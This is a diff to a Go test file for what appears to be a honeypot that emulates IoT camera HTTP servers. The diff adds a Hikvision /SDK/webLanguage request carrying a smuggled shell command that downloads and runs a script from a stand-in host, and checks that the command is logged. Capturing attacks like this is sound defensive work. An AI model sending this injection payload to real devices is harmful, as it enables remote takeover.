@@ -44,4 +44,14 @@ func TestUcHttpdResponses(t *testing.T) {
 	if cgiResp.Status != http.StatusOK || !strings.Contains(string(cgiResp.Body), "HI3520D") {
 		t.Errorf("GET /cgi-bin/hi3510/param.cgi => status=%d body=%q", cgiResp.Status, string(cgiResp.Body))
 	}
+
+	hikBody := `<?xml version="1.0" encoding="UTF-8"?><language>$(cd /tmp;wget http://198.51.100.2:8000/p.sh -O p.sh;sh p.sh)</language>`
+	hikReq := httptest.NewRequest(http.MethodPut, "/SDK/webLanguage", strings.NewReader(hikBody))
+	hikResp := app.Respond(hikReq, []byte(hikBody), run)
+	if hikResp.Status != http.StatusOK || !strings.Contains(string(hikResp.Body), "<statusString>OK</statusString>") {
+		t.Errorf("PUT /SDK/webLanguage => status=%d body=%q", hikResp.Status, string(hikResp.Body))
+	}
+	if gotMethod != "hikvision-weblanguage" || gotUser != "root" || gotCmd != "cd /tmp;wget http://198.51.100.2:8000/p.sh -O p.sh;sh p.sh" {
+		t.Errorf("hikvision runner got (%q, %q, %q)", gotMethod, gotUser, gotCmd)
+	}
 }
